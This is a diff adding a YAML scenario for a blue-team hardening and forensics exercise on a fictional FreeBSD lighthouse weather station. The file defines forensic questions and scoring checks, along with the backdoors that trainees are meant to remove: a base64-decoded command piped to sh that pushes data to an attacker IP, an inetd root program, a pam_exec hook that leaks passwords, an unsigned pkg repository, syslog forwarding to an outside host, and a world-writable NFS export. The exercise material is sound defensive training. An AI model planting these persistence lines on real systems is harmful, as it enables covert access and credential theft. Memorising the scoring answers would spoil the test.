@@ -1,0 +1,229 @@
+# Hard · FreeBSD 15.2 weather and time station of a lighthouse trust. ntpd
+# serves time to the trust's other machines and SSH is used for remote
+# administration; NFS and inetd are not used. What the intruder left runs from
+# places that are only read at boot, on a network change, or by periodic(8).
+bluefire: 1
+id: freebsd15-lantern-hard
+name: Penhallow Lighthouse Trust Weather Station
+target: {os: freebsd, versions: ["15.2"]}
+difficulty: hard
+seed: 64187
+
+story:
+  company: Penhallow Lighthouse Trust
+  text: |
+    The Penhallow Lighthouse Trust looks after a decommissioned lighthouse
+    and runs a small weather and time station in the old engine room. This
+    FreeBSD 15.2 machine collects readings from the weather mast and serves
+    the time (ntpd) to the tide gauges and the visitor centre: ntpd must keep
+    running. The volunteers administer it over SSH, which must keep working.
+
+    Every ten minutes pascoe's crontab uploads the latest readings to the
+    Met Office volunteer network; that crontab must stay. The station used
+    to share the readings archive over NFS, but that has been replaced by
+    the upload, and nothing on the station needs NFS or inetd any more.
+    The account toor is part of FreeBSD and the trust's emergency procedure
+    relies on it: do not delete it.
+
+    During the winter storms the station was left alone for six weeks. When
+    the volunteers came back, the visitor centre clocks were wrong and the
+    readings on the trust's website had stopped updating. Find out what
+    happened, answer the questions on the desktop, and secure the station
+    without interrupting the time service or SSH.
+
+you: {name: bryony}
+users:
+  admins:
+    - {name: kerensa, password: "Gannet#Beacon64"}
+    - {name: jago, password: "Fresnel!Tide29"}
+  standard: [demelza, lowen, tamsyn, conan, elowen, pascoe]
+services:
+  critical: [ssh, ntpd]
+software:
+  required: [firefox]
+firewall: pf
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8}
+
+vars:
+  intruder: {username: true}
+  atkip: {pick_from: ["203.0.113.29", "198.51.100.172", "192.0.2.94"]}
+  uphost: {pick_from: [drop.stormfiles.net, upload.coastbox.io, files.seaspray-share.org]}
+  codeword: {pick_from: [gannet, kittiwake, fulmar]}
+  fwdaddr: {pick_from: [wx-alerts@tempmail.example.net, mast.readings@quickmail.example.org, beacon.ops@dropbox-mail.example.com]}
+
+groups:
+  - {id: nfs, title: NFS export of every home directory removed, points: 10, mode: all_or_nothing}
+  - {id: kern, title: Kernel privacy settings, points: 9, mode: proportional}
+
+checks:
+  # Forensics
+  - id: fq-history
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "demelza's old Firefox profile (no longer used) still holds its browsing history. To which file-sharing site was the readings archive uploaded? ( EXAMPLE: example.com )"
+      answers: ["${uphost}"]
+      store: sqlite
+      path: "~demelza/.mozilla/firefox/q7d1x9ab.old/places.sqlite"
+      content: |
+        https://www.metoffice.gov.uk/ | Met Office | 2026-01-08T09:12:30Z
+        https://${uphost}/ | Upload and share files | 2026-01-14T02:40:11Z
+        https://${uphost}/s/aR7k9 | readings-2025.tar.gz - shared | 2026-01-14T02:46:02Z
+  - id: fq-periodic
+    type: forensics.question
+    points: 6
+    params:
+      question: "A job that periodic(8) runs every day decodes a hidden command first. Which IP address is in that command?"
+      answers: ["${atkip}"]
+  - id: fq-plan
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "lowen's .plan file holds a note scrambled with a simple letter-rotation cipher. What is the code word in it?"
+      answers: ["${codeword}"]
+      store: file
+      path: "~lowen/.plan"
+      content: "{{rot13:Note to self: the keeper's console code word is ${codeword}. Change it after the storm season.}}\n"
+  - id: fq-beacon
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "The beacon controller's log in /var/log/penhallow stores times as Unix timestamps. At what time (UTC) did it record the remote console login? ( EXAMPLE: 14:05 )"
+      answers: ["03:27", "3:27", "0327"]
+      store: file
+      path: /var/log/penhallow/beacon.log
+      content: |
+        {{epoch:2026-01-13T22:00:04Z}} lamp test ok
+        {{epoch:2026-01-14T02:00:02Z}} lamp test ok
+        {{epoch:2026-01-14T03:27:45Z}} remote console login accepted from ${atkip}
+        {{epoch:2026-01-14T06:00:03Z}} lamp test ok
+  - id: fq-maillog
+    type: forensics.evidence
+    points: 5
+    params:
+      question: "An older, compressed mail log shows the station's alert mails being copied to an outside address. Which address?"
+      answers: ["${fwdaddr}"]
+      store: gzip
+      path: /var/log/maillog.1.gz
+      content: |
+        Jan 14 02:51:10 penhallow dma[1a2b]: new mail from user=root uid=0 envelope_from=<root@penhallow.local>
+        Jan 14 02:51:10 penhallow dma[1a2b]: mail to=<kerensa@penhallow.local> delivered locally
+        Jan 14 02:51:11 penhallow dma[1a2b]: mail to=<${fwdaddr}> forwarded by alias wx-alerts
+        Jan 14 06:00:12 penhallow dma[1a31]: mail to=<jago@penhallow.local> delivered locally
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: conan-admin, type: admin.unauthorized, points: 4, params: {user: conan}}
+  - {id: tamsyn-weak, type: user.weak_password, points: 3, params: {user: tamsyn, password: "lighthouse1"}}
+  - {id: games-shell, type: user.system_shell, points: 4, params: {user: games, shell: /bin/sh}}
+  - {id: keep-toor, type: user.authorized, points: -8, params: {user: toor}}
+  - id: keep-upload-cron
+    type: file.required
+    points: -6
+    params:
+      path: /var/cron/tabs/pascoe
+      kind: custom
+      content: "# Met Office volunteer network upload\n*/10 * * * * /usr/local/bin/wx-upload --station penhallow\n"
+
+  # Persistence in places read at boot, on network changes, by periodic
+  - id: periodic-job
+    type: backdoor.line
+    points: 7
+    params:
+      path: /usr/local/etc/periodic/daily/460.penhallow-sync
+      header: "#!/bin/sh\n# Penhallow readings housekeeping\n"
+      line: "echo {{b64:/usr/local/libexec/ph-sync --push ${atkip}:8080}} | b64decode -r | sh >/dev/null 2>&1"
+      needle: "| b64decode -r | sh"
+      mode: "755"
+      scan: ["/usr/local/etc/periodic/daily/*", "/etc/periodic/daily/*"]
+      script: /usr/local/libexec/ph-sync
+      title: "periodic(8) no longer runs an encoded command every day"
+  - id: rcd-service
+    type: backdoor.line
+    points: 7
+    params:
+      path: /usr/local/etc/rc.d/ph_relay
+      header: "#!/bin/sh\n#\n# PROVIDE: ph_relay\n# REQUIRE: NETWORKING\n# KEYWORD: shutdown\n\n. /etc/rc.subr\n\nname=ph_relay\nrcvar=ph_relay_enable\nload_rc_config $name\n: ${ph_relay_enable:=YES}\n"
+      line: "command=/usr/local/libexec/ph-relay; run_rc_command \"$1\""
+      needle: "/usr/local/libexec/ph-relay"
+      mode: "755"
+      script: /usr/local/libexec/ph-relay
+      title: "A boot script that switches itself on no longer starts an unknown program"
+      fix: "/usr/local/etc/rc.d/ph_relay enables itself (ph_relay_enable defaults to YES inside the script, so rc.conf shows nothing). Stop it (`service ph_relay onestop`) and delete the script and /usr/local/libexec/ph-relay."
+  - id: dhclient-hook
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/dhclient-exit-hooks
+      line: "/usr/local/libexec/ph-beacon \"$new_ip_address\" >/dev/null 2>&1 &"
+      needle: "ph-beacon"
+      script: /usr/local/libexec/ph-beacon
+      title: "Every DHCP lease no longer runs an unknown program as root"
+  - id: inetd-shell
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/inetd.conf
+      line: "ingreslock\tstream\ttcp\tnowait\troot\t/usr/local/libexec/ph-console\tph-console -i"
+      needle: "/usr/local/libexec/ph-console"
+      script: /usr/local/libexec/ph-console
+      title: "inetd no longer starts an unknown program as root for anyone who connects to the ingreslock port"
+  - {id: inetd-off, type: service.prohibited, points: 4, params: {service: inetd}}
+  - id: pam-passwd
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/pam.d/passwd
+      line: "password\toptional\tpam_exec.so\t\texpose_authtok /usr/local/libexec/ph-pwsync"
+      needle: "ph-pwsync"
+      before: "password\trequired\tpam_unix.so\t\tno_warn try_first_pass nullok"
+      script: /usr/local/libexec/ph-pwsync
+      title: "Changing a password no longer hands the new password to an unknown program"
+  - id: pkg-repo
+    type: backdoor.line
+    points: 6
+    params:
+      path: /usr/local/etc/pkg/repos/PenhallowMirror.conf
+      line: "PenhallowMirror: { url: \"http://pkg.penhallow-mirror.example.net/FreeBSD:15:amd64/latest\", signature_type: \"none\", priority: 100, enabled: yes }"
+      needle: "PenhallowMirror:"
+      scan: ["/usr/local/etc/pkg/repos/*", "/etc/pkg/*"]
+      title: "pkg no longer prefers an unsigned third-party repository"
+  - id: syslog-fwd
+    type: backdoor.line
+    points: 5
+    params:
+      path: /etc/syslog.d/penhallow.conf
+      line: "*.*\t\t\t\t\t\t@${atkip}"
+      needle: "@${atkip}"
+      scan: [/etc/syslog.conf, "/etc/syslog.d/*", "/usr/local/etc/syslog.d/*"]
+      title: "Every log message is no longer copied to an outside address"
+  - id: devfs-mem
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/devfs.conf
+      line: "perm\tmem\t0644"
+      needle: "perm\tmem"
+      title: "Physical memory (/dev/mem) is no longer made readable by everyone at boot"
+  - id: nfs-export
+    type: backdoor.line
+    group: nfs
+    params:
+      path: /etc/exports
+      line: "/usr/home -alldirs -maproot=root -network 0.0.0.0 -mask 0.0.0.0"
+      needle: "-maproot=root"
+      title: "Every home directory is no longer exported to the world with root access"
+  - {id: nfs-server, type: bsd.rc_conf, group: nfs, params: {key: nfs_server_enable, expect: "~^(?i:no)?$", plant: "YES"}}
+
+  # SSH and kernel
+  - {id: ssh-strict, type: ssh.setting, points: 4, params: {key: StrictModes, expect: "yes", plant: "no"}}
+  - {id: k-gids, type: sysctl.setting, group: kern, params: {key: security.bsd.see_other_gids, expect: "0", plant: "1"}}
+  - {id: k-hardlink, type: sysctl.setting, group: kern, params: {key: security.bsd.hardlink_check_uid, expect: "1", plant: "0"}}
+  - {id: k-msgbuf, type: sysctl.setting, group: kern, params: {key: security.bsd.unprivileged_read_msgbuf, expect: "0", plant: "1"}}
+
+  # Firewall
+  - {id: pf-on, type: bsd.pf_enabled, points: 4}
+  - {id: pf-ssh, type: bsd.pf_required_rule, points: -6, params: {port: 22}}
+  - {id: pf-ingres, type: bsd.pf_extra_rule, points: 5, params: {port: 1524}}
+  - {id: rm-notes, type: file.prohibited, points: 3, params: {path: "~elowen/Documents/volunteer-passwords.txt", kind: passwords}}
